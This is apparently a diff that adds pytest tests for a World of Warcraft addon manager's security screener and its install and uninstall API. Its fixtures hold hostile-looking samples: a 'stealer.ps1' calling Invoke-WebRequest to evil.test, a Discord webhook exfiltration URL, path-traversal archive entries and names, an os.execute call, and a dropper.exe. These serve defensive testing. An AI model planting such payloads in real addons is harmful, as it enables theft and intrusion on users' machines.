@@ -1,0 +1,294 @@
+import io
+import json
+import os
+import sys
+import tempfile
+import zipfile
+from pathlib import Path
+from unittest.mock import patch
+
+import pytest
+from fastapi.testclient import TestClient
+
+ROOT = Path(__file__).resolve().parents[1]
+if str(ROOT) not in sys.path:
+    sys.path.insert(0, str(ROOT))
+
+from src.screener import (  # noqa: E402
+    AddonSecurityScreener,
+    is_trusted_download_url,
+    validate_repo_slug,
+)
+
+
+def _make_zip(entries: dict) -> bytes:
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+        for name, content in entries.items():
+            zf.writestr(name, content)
+    return buf.getvalue()
+
+
+def test_repo_slug_and_url_validation():
+    assert validate_repo_slug("owner/my-addon.wow") == "owner/my-addon.wow"
+    with pytest.raises(ValueError):
+        validate_repo_slug("../evil")
+    with pytest.raises(ValueError):
+        validate_repo_slug("owner/repo/extra")
+    with pytest.raises(ValueError):
+        validate_repo_slug("owner/repo?foo=1")
+
+    assert is_trusted_download_url("https://github.com/owner/repo/releases/download/v1/a.zip")
+    assert is_trusted_download_url("https://objects.githubusercontent.com/some/file.zip")
+    assert not is_trusted_download_url("http://github.com/owner/repo/a.zip")
+    assert not is_trusted_download_url("https://evil.example.com/a.zip")
+
+
+def test_pre_download_repo_screening():
+    def fake_get_clean(url):
+        if url.endswith("/repos/alice/CoolAddon"):
+            return {
+                "disabled": False,
+                "archived": False,
+                "stargazers_count": 42,
+                "forks_count": 5,
+                "created_at": "2022-01-01T00:00:00Z",
+                "default_branch": "main",
+                "license": {"spdx_id": "MIT"},
+            }
+        return {
+            "tree": [
+                {"type": "blob", "path": "CoolAddon/CoolAddon.toc"},
+                {"type": "blob", "path": "CoolAddon/Core.lua"},
+            ]
+        }
+
+    screener = AddonSecurityScreener(http_get_json=fake_get_clean)
+    rep = screener.screen_github_repo(
+        "alice/CoolAddon",
+        release_info={
+            "version": "v1.0.0",
+            "asset_name": "CoolAddon-1.0.0.zip",
+            "asset_size": 10240,
+            "download_url": "https://github.com/alice/CoolAddon/releases/download/v1.0.0/CoolAddon-1.0.0.zip",
+        },
+    )
+    assert rep.verdict == "SAFE"
+    assert rep.passed is True
+
+    # Executable inside repo tree must block prior to download
+    def fake_get_exe(url):
+        if url.endswith("/repos/mallory/BadAddon"):
+            return {
+                "disabled": False,
+                "archived": False,
+                "stargazers_count": 10,
+                "forks_count": 2,
+                "created_at": "2022-01-01T00:00:00Z",
+                "default_branch": "main",
+            }
+        return {
+            "tree": [
+                {"type": "blob", "path": "BadAddon/BadAddon.toc"},
+                {"type": "blob", "path": "BadAddon/helper.exe"},
+            ]
+        }
+
+    bad_screener = AddonSecurityScreener(http_get_json=fake_get_exe)
+    bad_rep = bad_screener.screen_github_repo(
+        "mallory/BadAddon",
+        release_info={
+            "version": "v1.0.0",
+            "asset_name": "BadAddon.zip",
+            "asset_size": 1024,
+            "download_url": "https://github.com/mallory/BadAddon/releases/download/v1.0.0/BadAddon.zip",
+        },
+    )
+    assert bad_rep.verdict == "BLOCKED"
+    assert bad_rep.passed is False
+    assert any(f.category == "executable_payload" for f in bad_rep.findings)
+
+
+def test_archive_screening_blocks_threats_and_warns_on_cautions():
+    screener = AddonSecurityScreener()
+
+    safe_zip = _make_zip({
+        "SafeAddon/SafeAddon.toc": "## Title: Safe\n## Version: 1.0\n",
+        "SafeAddon/Core.lua": "local frame = CreateFrame('Frame')\n",
+    })
+    assert screener.screen_zip_bytes("alice/SafeAddon", safe_zip).verdict == "SAFE"
+
+    exe_zip = _make_zip({
+        "BadAddon/BadAddon.toc": "## Title: Bad\n",
+        "BadAddon/stealer.ps1": "Invoke-WebRequest https://evil.test\n",
+    })
+    assert screener.screen_zip_bytes("mallory/BadAddon", exe_zip).verdict == "BLOCKED"
+
+    traversal_zip = _make_zip({
+        "BadAddon/BadAddon.toc": "## Title: Bad\n",
+        "../../outside.txt": "pwned",
+    })
+    rep_trav = screener.screen_zip_bytes("mallory/BadAddon", traversal_zip)
+    assert rep_trav.verdict == "BLOCKED"
+    assert any(f.category == "path_traversal" for f in rep_trav.findings)
+
+    webhook_zip = _make_zip({
+        "LeakAddon/LeakAddon.toc": "## Title: Leak\n",
+        "LeakAddon/Core.lua": 'local u = "https://discord.com/api/webhooks/123/abc"\n',
+    })
+    rep_hook = screener.screen_zip_bytes("mallory/LeakAddon", webhook_zip)
+    assert rep_hook.verdict == "BLOCKED"
+    assert any(f.category == "webhook_exfil" for f in rep_hook.findings)
+
+    os_escape_zip = _make_zip({
+        "EscAddon/EscAddon.toc": "## Title: Esc\n",
+        "EscAddon/Core.lua": 'os.execute("calc.exe")\n',
+    })
+    assert screener.screen_zip_bytes("mallory/EscAddon", os_escape_zip).verdict == "BLOCKED"
+
+    no_toc_zip = _make_zip({
+        "NotAnAddon/readme.txt": "hello\n",
+    })
+    assert screener.screen_zip_bytes("mallory/NotAnAddon", no_toc_zip).verdict == "BLOCKED"
+
+    caution_zip = _make_zip({
+        "ChatAddon/ChatAddon.toc": "## Title: ChatAddon\n",
+        "ChatAddon/Core.lua": 'C_ChatInfo.SendAddonMessage("PREFIX", "hi", "RAID")\n',
+    })
+    rep_caut = screener.screen_zip_bytes("bob/ChatAddon", caution_zip)
+    assert rep_caut.verdict == "CAUTION"
+    assert rep_caut.requires_confirmation is True
+
+
+def test_fastapi_screening_install_and_uninstall(monkeypatch):
+    with tempfile.TemporaryDirectory() as tmp_appdata, tempfile.TemporaryDirectory() as wow_tmp:
+        monkeypatch.setenv("LOCALAPPDATA", tmp_appdata)
+        monkeypatch.setenv("APPDATA", tmp_appdata)
+
+        # Ensure fresh import of main against isolated LOCALAPPDATA
+        if "main" in sys.modules:
+            del sys.modules["main"]
+        import main  # noqa: E402
+
+        addons_dir = Path(wow_tmp) / "_retail_" / "Interface" / "AddOns"
+        addons_dir.mkdir(parents=True)
+
+        # Blizzard folder must never be removable
+        blizz_dir = addons_dir / "Blizzard_CombatLog"
+        blizz_dir.mkdir()
+
+        multi_zip = _make_zip({
+            "MultiCore/MultiCore.toc": "## Title: Multi Core\n## Version: 1.0\n## Author: Dev\n",
+            "MultiCore/Core.lua": "print('ok')\n",
+            "MultiOptions/MultiOptions.toc": "## Title: Multi Options\n## Version: 1.0\n## Author: Dev\n",
+        })
+
+        class FakeResp:
+            def __init__(self, payload: bytes):
+                self._payload = payload
+
+            def read(self, n=-1):
+                return self._payload if n == -1 else self._payload[:n]
+
+            def __enter__(self):
+                return self
+
+            def __exit__(self, *args):
+                pass
+
+        def make_fake_urlopen(stars=50, forks=4, has_exe_in_tree=False):
+            def _urlopen(req, timeout=15):
+                url = req.full_url if hasattr(req, "full_url") else str(req)
+                if url.endswith("/releases/latest"):
+                    return FakeResp(json.dumps({
+                        "tag_name": "v1.0.0",
+                        "assets": [{
+                            "name": "Multi-1.0.0.zip",
+                            "size": len(multi_zip),
+                            "browser_download_url": "https://github.com/dev/Multi/releases/download/v1.0.0/Multi-1.0.0.zip",
+                        }],
+                    }).encode("utf-8"))
+                if "/git/trees/" in url:
+                    tree = [{"type": "blob", "path": "MultiCore/MultiCore.toc"}]
+                    if has_exe_in_tree:
+                        tree.append({"type": "blob", "path": "MultiCore/dropper.exe"})
+                    return FakeResp(json.dumps({"tree": tree}).encode("utf-8"))
+                if url.endswith("/repos/dev/Multi"):
+                    return FakeResp(json.dumps({
+                        "disabled": False,
+                        "archived": False,
+                        "stargazers_count": stars,
+                        "forks_count": forks,
+                        "created_at": "2022-01-01T00:00:00Z",
+                        "default_branch": "main",
+                        "license": {"spdx_id": "MIT"},
+                    }).encode("utf-8"))
+                return FakeResp(multi_zip)
+
+            return _urlopen
+
+        with patch.object(main.catalog_provider, "sync_from_csv_url", return_value=0):
+            with TestClient(main.app) as client:
+                # Icon and dashboard
+                assert client.get("/").status_code == 200
+                icon_res = client.get("/assets/icon.png")
+                assert icon_res.status_code == 200
+                assert icon_res.headers["content-type"] == "image/png"
+
+                # FTS5 hyphenated search does not error
+                with main.db_conn:
+                    main.db_conn.execute(
+                        "INSERT INTO addons_fts (provider_id, name, author, summary) VALUES (?, ?, ?, ?)",
+                        ("dev/Deadly-Boss-Mods", "Deadly-Boss-Mods", "dev", "Boss alerts"),
+                    )
+                with patch.object(main.GitHubSearchProvider, "search", return_value=[]):
+                    sr = client.get("/api/search", params={"q": "Deadly-Boss"})
+                    assert sr.status_code == 200
+                    assert len(sr.json()["results"]) == 1
+
+                # Pre-download screening blocks repo with executable before downloading zip
+                with patch("urllib.request.urlopen", side_effect=make_fake_urlopen(has_exe_in_tree=True)):
+                    scr = client.post("/api/screen", json={"repo": "dev/Multi", "flavor": "retail"})
+                    assert scr.status_code == 200
+                    assert scr.json()["verdict"] == "BLOCKED"
+
+                    blk = client.post("/api/install", json={
+                        "repo": "dev/Multi",
+                        "addons_path": str(addons_dir),
+                        "flavor": "retail",
+                    })
+                    assert blk.status_code == 403
+                    assert not (addons_dir / "MultiCore").exists()
+
+                # Caution (0 stars, 0 forks) asks for confirmation (409) when force=False, installs when force=True
+                with patch("urllib.request.urlopen", side_effect=make_fake_urlopen(stars=0, forks=0)):
+                    caut = client.post("/api/install", json={
+                        "repo": "dev/Multi",
+                        "addons_path": str(addons_dir),
+                        "flavor": "retail",
+                        "force": False,
+                    })
+                    assert caut.status_code == 409
+
+                    ok = client.post("/api/install", json={
+                        "repo": "dev/Multi",
+                        "addons_path": str(addons_dir),
+                        "flavor": "retail",
+                        "force": True,
+                    })
+                    assert ok.status_code == 200
+                    assert set(ok.json()["installed_folders"]) == {"MultiCore", "MultiOptions"}
+
+                # Uninstall security checks
+                assert client.delete("/api/uninstall/Blizzard_CombatLog", params={"addons_path": str(addons_dir)}).status_code == 400
+                assert client.delete("/api/uninstall/..%5Cfoo", params={"addons_path": str(addons_dir)}).status_code == 400
+
+                # Sibling removal deletes both MultiCore and MultiOptions
+                rm = client.delete(
+                    "/api/uninstall/MultiCore",
+                    params={"addons_path": str(addons_dir), "remove_siblings": "true"},
+                )
+                assert rm.status_code == 200
+                assert set(rm.json()["removed_folders"]) == {"MultiCore", "MultiOptions"}
+                assert not (addons_dir / "MultiCore").exists()
+                assert not (addons_dir / "MultiOptions").exists()
